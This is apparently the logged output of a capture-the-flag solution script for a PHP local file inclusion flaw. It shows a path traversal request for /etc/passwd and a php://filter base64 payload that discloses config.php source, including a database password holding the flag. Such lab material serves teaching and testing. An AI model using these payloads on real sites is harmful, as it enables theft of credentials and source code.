@@ -1,0 +1,11 @@
+[*] Normal use
+    page=about: (200, '<p>About this site.</p>\n')
+[*] Traversal: try a file that does not end in .php (the suffix gets appended)
+    page=../../../../etc/passwd: 
+[*] Including config directly EXECUTES it: PHP runs, output is empty
+    page=config: (200, '')
+[*] php://filter base64-encodes the file before include, so we see the source
+    raw: PD9waHAKJGRiX3Bhc3MgPSAnRkxBR3twaHBfZmlsdGVyX3JlYWRzX3NvdXJjZX0nOwo=
+    decoded config.php: <?php
+$db_pass = 'FLAG{php_filter_reads_source}';
+[+] FLAG: FLAG{php_filter_reads_source}
